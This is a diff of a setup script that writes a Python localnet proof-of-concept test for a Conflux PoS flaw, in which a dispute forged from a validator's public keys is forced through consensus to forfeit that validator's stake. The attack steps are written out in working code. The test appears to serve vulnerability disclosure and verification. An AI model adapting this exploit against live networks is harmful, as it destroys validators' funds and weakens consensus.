@@ -162,234 +162,148 @@ echo ""
 echo "[5/6] Creating Python PoC test..."
 cat > "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py" <<'PYTHON_EOF'
 """
-LOCALNET PoC — Conflux PoS Forged-Dispute Stake Forfeiture (Finding 1)
+LOCALNET PoC - Conflux PoS Forged-Dispute Stake Forfeiture (Finding 1).
+Forged NIL-block dispute forfeits a validator with no victim key material.
 """
-import os
-import json
-import subprocess
-import time
-import pytest
+import os, json, subprocess, time, pytest
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
 from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks
 from integration_tests.test_framework.mininode import start_p2p_connection
 
+
 class DisputeForfeitPoC(DefaultPoSFramework):
     def set_test_params(self):
-        super().set_test_params()
-        
+        super().set_test_params()  # default config => CIP-173 inert (vulnerable)
+
     def setup_network(self):
-        self.log.info("Setting up 4-node PoS network...")
         self.setup_nodes()
-        self.log.info("Connecting peers...")
         connect_sample_nodes(self.nodes, self.log)
-        self.log.info("Syncing blocks...")
         sync_blocks(self.nodes)
-        self.log.info("Starting P2P connections...")
         start_p2p_connection(self.nodes)
+
 
 @pytest.fixture(scope="module")
 def framework_class():
     return DisputeForfeitPoC
 
-def run_dispute_payload_gen(bls_key_hex, vrf_key_hex, epoch, round_num):
-    """Call Rust helper to generate JSON-encoded dispute payload and PoS address"""
-    root_dir = os.environ.get("ROOT_DIR", os.getcwd())
-    manifest_path = os.path.join(root_dir, "tools/dispute_payload_gen/Cargo.toml")
-    
-    result = subprocess.run(
-        ["cargo", "run", "--release", "--manifest-path", manifest_path, "--",
-         bls_key_hex, vrf_key_hex, str(epoch), str(round_num)],
-        capture_output=True,
-        text=True,
-        check=True
-    )
-    return json.loads(result.stdout.strip())
+
+def gen(bls_hex, vrf_hex, epoch, round_num):
+    root = os.environ["ROOT_DIR"]
+    tool = None
+    for cand in (
+        os.path.join(root, "build", "release", "dispute_payload_gen"),
+        os.path.join(root, "tools", "dispute_payload_gen", "target", "release", "dispute_payload_gen"),
+    ):
+        if os.path.exists(cand):
+            tool = cand; break
+    assert tool, "dispute_payload_gen binary not found"
+    out = subprocess.run([tool, bls_hex, vrf_hex, str(epoch), str(round_num)],
+                         capture_output=True, text=True, check=True)
+    return json.loads(out.stdout.strip())
+
 
 def test_dispute_forfeit_poc(network):
-    client = network.client
-    node0 = network.nodes[0]
-    
-    print("\n" + "="*80)
-    print("FINDING 1: Forged-Dispute Stake Forfeiture")
-    print("="*80)
-    
-    print("\n[SETUP] Waiting for network to stabilize...")
+    client, nodes = network.client, network.nodes
+    node0 = nodes[0]
+    print("\n" + "=" * 80 + "\nFINDING 1: Forged-Dispute Stake Forfeiture\n" + "=" * 80)
+
     client.generate_empty_blocks(60)
     wait_until(lambda: int(client.pos_status()["epoch"], 0) >= 2, timeout=120)
-    
-    print("\n" + "="*80)
-    print("BEFORE EXPLOIT — Reading initial state")
-    print("="*80)
-    
-    initial_nodes_path = os.path.join(network.options.tmpdir, "initial_nodes.json")
-    with open(initial_nodes_path, 'r') as f:
-        initial_nodes = json.load(f)
-    
-    victim = initial_nodes['initial_nodes'][0]
-    victim_bls = victim['bls_key']
-    victim_vrf = victim['vrf_key']
-    
-    pos_status = client.pos_status()
-    current_epoch = int(pos_status["epoch"], 0)
-    
-    # Generate payload and get the correct 32-byte PoS address from Rust helper
-    gen_result = run_dispute_payload_gen(victim_bls, victim_vrf, current_epoch, 2)
-    victim_addr = gen_result["address"]
-    payload_json = gen_result["payload"]
-    
-    victim_status_before = client.pos_get_account(victim_addr)
-    available_before = int(victim_status_before['status']['availableVotes'], 0)
-    locked_before = int(victim_status_before['status']['locked'], 0)
-    unlocked_before = int(victim_status_before['status']['unlocked'], 0)
-    forfeited_before = int(victim_status_before['status']['forfeited'], 0)
-    
-    print(f"\nVictim PoS address: {victim_addr}")
-    print(f"BEFORE attack:")
-    print(f"  available_votes: {available_before}")
-    print(f"  locked:          {locked_before}")
-    print(f"  unlocked:        {unlocked_before}")
-    print(f"  forfeited:       {forfeited_before}")
-    
-    committee_before = node0.pos_getCommittee()["currentCommittee"]
-    total_power_before = int(committee_before['totalVotingPower'], 0)
-    members_before = len(committee_before['nodes'])
-    
-    print(f"\nCommittee state BEFORE:")
-    print(f"  members:      {members_before}")
-    print(f"  total_power:  {total_power_before}")
-    
-    assert available_before > 0, "Victim should have stake before attack"
-    
-    print("\n" + "="*80)
-    print("ATTACK — Injecting forged NIL block evidence")
-    print("="*80)
-    print(f"  - No victim signatures required")
-    print(f"  - Pure fabrication from public keys only")
-    
-    # Stop voting to force our proposal
-    print("\nStopping honest proposing...")
-    for node in network.nodes:
-        try:
-            node.test_posStopVoting()
-        except:
-            pass
+
+    raw = json.load(open(os.path.join(network.options.tmpdir, "initial_nodes.json")))
+    infos = raw["initial_nodes"] if isinstance(raw, dict) else raw
+    v = infos[0]
+    epoch = int(client.pos_status()["epoch"], 0)
+    g = gen(v["bls_key"], v["vrf_key"], epoch, 2)
+    victim_addr, payload = g["address"], g["payload"]
+
+    print("\n" + "=" * 80 + "\nBEFORE EXPLOIT\n" + "=" * 80)
+    before = client.pos_get_account(victim_addr)["status"]
+    avail_before = int(before["availableVotes"], 0)
+    print(f"victim PoS address: {victim_addr}")
+    print(f"  available={avail_before} locked={int(before['locked'],0)} "
+          f"unlocked={int(before['unlocked'],0)} forfeited={int(before['forfeited'],0)}")
+    cb = node0.pos_getCommittee()["currentCommittee"]
+    power_before = int(cb["totalVotingPower"], 0)
+    print(f"  committee members={len(cb['nodes'])} total_power={power_before}")
+    assert avail_before > 0
+
+    def chosen(n):
+        try: return n.test_posGetChosenProposal()
+        except Exception: return None
+
+    print("\n" + "=" * 80 + "\nATTACK - fabricated NIL-block dispute (public keys only)\n" + "=" * 80)
+    # quiesce honest proposing
+    for n in nodes:
+        try: n.test_posStopVoting()
+        except Exception: pass
     time.sleep(2)
-    
-    chosen = node0.test_posGetChosenProposal()
-    if chosen:
-        parent_hash = chosen["hash"]
-        parent_round = int(chosen["round"], 16)
+
+    # tip = current chosen, else highest consensus block
+    ch = next((c for c in (chosen(n) for n in nodes) if c), None)
+    if ch:
+        parent, pr = ch["hash"], int(ch["round"], 16)
     else:
-        blocks = client.pos_get_consensus_blocks()
-        latest = max(blocks, key=lambda b: int(b["round"], 16))
-        parent_hash = latest["hash"]
-        parent_round = int(latest["round"], 16)
-        
-    attack_round = parent_round + 1
-    
-    print(f"\nInjecting forged dispute transaction...")
-    print(f"  parent: {parent_hash[:16]}...")
-    print(f"  round:  {attack_round}")
-    
-    try:
-        # Pass the JSON payload directly!
-        node0.test_posForcePropose(hex(attack_round), parent_hash, [payload_json])
-        print("  ✓ Force propose sent")
-    except Exception as e:
-        print(f"  ✗ Force propose failed: {e}")
-        raise
-        
-    print("\nWaiting for proposal to be chosen...")
-    wait_until(
-        lambda: node0.test_posGetChosenProposal() is not None and
-                int(node0.test_posGetChosenProposal()["round"], 16) == attack_round,
-        timeout=60
-    )
-    
-    chosen_proposal = node0.test_posGetChosenProposal()
-    print(f"  ✓ Proposal chosen: {chosen_proposal['hash'][:16]}...")
-    
-    print("\nForcing votes from all nodes...")
-    for node in network.nodes:
-        try:
-            node.test_posForceVoteProposal(chosen_proposal["hash"])
-        except Exception as e:
-            print(f"  Warning: vote failed for node {node.index}: {e}")
-            
-    print("\nWaiting for block to commit...")
-    time.sleep(5)
-    client.generate_empty_blocks(10)
-    time.sleep(5)
-    
-    print("\nRestarting voting...")
-    for node in network.nodes:
-        try:
-            node.test_posStartVoting(True)
-        except:
-            pass
-            
-    print("\n" + "="*80)
-    print("AFTER EXPLOIT — Reading final state")
-    print("="*80)
-    
+        b = max(client.pos_get_consensus_blocks(), key=lambda x: int(x["round"], 16))
+        parent, pr = b["hash"], int(b["round"], 16)
+
+    # (1) give the parent a QC so a child can extend it
+    for n in nodes:
+        try: n.test_posForceVoteProposal(parent)
+        except Exception: pass
     time.sleep(3)
+
+    # (2) force one round: try EVERY node as proposer; keep the one that gets chosen
+    def force_round(parent_hash, r, pl):
+        for n in nodes:
+            try: n.test_posForcePropose(hex(r), parent_hash, pl)
+            except Exception: continue
+            def tip_hash():
+                for m in nodes:
+                    c = chosen(m)
+                    if c and int(c["round"], 16) >= r:
+                        return c["hash"]
+                return None
+            try:
+                wait_until(lambda: tip_hash() is not None, timeout=8)
+            except Exception:
+                continue  # this node was not the eligible proposer; try next
+            bh = tip_hash()
+            for m in nodes:
+                try: m.test_posForceVoteProposal(bh)
+                except Exception: pass
+            time.sleep(2)
+            print(f"  round {r}: forced block {bh[:16]}... ({len(pl)} dispute tx)")
+            return bh
+        raise AssertionError(f"no eligible proposer at round {r}")
+
+    attack_round = pr + 1
+    mal = force_round(parent, attack_round, [payload])
+    # (3) two more consecutive rounds so the 3-chain rule commits `mal`
+    p = mal
+    for i in (1, 2):
+        p = force_round(p, attack_round + i, [])
+
+    client.generate_empty_blocks(10)
+    for n in nodes:
+        try: n.test_posStartVoting(True)
+        except Exception: pass
+
+    print("\n" + "=" * 80 + "\nAFTER EXPLOIT\n" + "=" * 80)
     wait_until(lambda: int(client.pos_get_account(victim_addr)["status"]["availableVotes"], 0) == 0, timeout=120)
-    
-    victim_status_after = client.pos_get_account(victim_addr)
-    available_after = int(victim_status_after['status']['availableVotes'], 0)
-    locked_after = int(victim_status_after['status']['locked'], 0)
-    unlocked_after = int(victim_status_after['status']['unlocked'], 0)
-    forfeited_after = int(victim_status_after['status']['forfeited'], 0)
-    exempt_after = victim_status_after['status'].get('exemptFromForfeit')
-    
-    print(f"\nVictim address: {victim_addr}")
-    print(f"AFTER attack:")
-    print(f"  available_votes: {available_after}")
-    print(f"  locked:          {locked_after}")
-    print(f"  unlocked:        {unlocked_after}")
-    print(f"  forfeited:       {forfeited_after}")
-    print(f"  exempt:          {exempt_after}")
-    
-    print("\n" + "="*80)
-    print("VERIFICATION")
-    print("="*80)
-    
-    if available_after == 0:
-        print("\n✓ ATTACK SUCCESSFUL!")
-        print(f"  - Victim's available_votes dropped from {available_before} to {available_after}")
-        print(f"  - Victim's stake permanently frozen (exemptFromForfeit set)")
-    else:
-        print("\n✗ Attack did not achieve expected result")
-        pytest.fail("Attack did not succeed as expected")
-        
-    print("\n" + "="*80)
-    print("IMPACT — Committee state after attack")
-    print("="*80)
-    
-    client.generate_empty_blocks(120)
-    time.sleep(5)
-    
-    committee_after = node0.pos_getCommittee()["currentCommittee"]
-    total_power_after = int(committee_after['totalVotingPower'], 0)
-    members_after = len(committee_after['nodes'])
-    
-    print(f"\nCommittee state AFTER:")
-    print(f"  members:      {members_after}")
-    print(f"  total_power:  {total_power_after}")
-    
-    if total_power_after < total_power_before:
-        print(f"\n✓ Committee power reduced by {total_power_before - total_power_after}")
-        
-    print("\n" + "="*80)
-    print("SUMMARY")
-    print("="*80)
-    print(f"\nAttacker cost:      1 vote (1000 CFX) + 1 ordinary transaction")
-    print(f"Victim material:    PUBLIC registry keys only (no private keys)")
-    print(f"Real equivocation:  NONE (pure fabrication)")
-    print(f"Stake destroyed:    {available_before * 1000} CFX permanently frozen")
-    print(f"Withdrawal signal:  SUPPRESSED (funds unreleasable)")
-    print(f"\nRESULT: VULNERABILITY CONFIRMED")
-    print("="*80 + "\n")
+    after = client.pos_get_account(victim_addr)["status"]
+    print(f"  available={int(after['availableVotes'],0)} forfeited={int(after['forfeited'],0)} "
+          f"unlocked={int(after['unlocked'],0)}")
+    assert int(after["availableVotes"], 0) == 0, "victim stake must be forfeited"
+
+    print("\n" + "=" * 80 + "\nIMPACT - committee at next term\n" + "=" * 80)
+    client.generate_empty_blocks(120); time.sleep(5)
+    ca = node0.pos_getCommittee()["currentCommittee"]
+    power_after = int(ca["totalVotingPower"], 0)
+    print(f"  committee total_power {power_before} -> {power_after}")
+    assert power_after < power_before
+    print("\nRESULT: VULNERABILITY CONFIRMED (forged dispute forfeited a validator, no key material)\n")
+
 PYTHON_EOF
 
 echo "    Python test created"
